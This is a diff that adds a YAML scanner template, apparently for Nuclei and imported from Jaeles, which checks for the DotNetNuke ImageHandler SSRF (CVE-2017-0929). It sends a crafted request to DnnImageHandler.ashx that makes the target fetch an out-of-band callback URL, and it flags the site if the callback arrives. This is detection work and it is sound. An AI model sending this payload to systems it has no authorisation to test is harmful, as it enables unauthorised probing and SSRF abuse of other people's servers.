@@ -1,0 +1,25 @@
+id: jaeles-dotnetnuke-imagehandler-ssrf
+name: DotNetNuke ImageHandler SSRF (CVE-2017-0929)
+severity: info
+tags:
+- cves
+- cve
+- ssrf
+- jaeles
+references:
+- https://hackerone.com/reports/482634
+info:
+  imported-from: jaeles
+  cve-id: CVE-2017-0929
+requests:
+- method: GET
+  path:
+  - /DnnImageHandler.ashx?mode=file&url={{interactsh-url}}
+  headers:
+    User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:55.0) Gecko/20100101 Firefox/55
+  redirects: false
+  matchers:
+  - type: dsl
+    dsl:
+    - contains(interactsh_protocol, "http")
+  matchers-condition: or
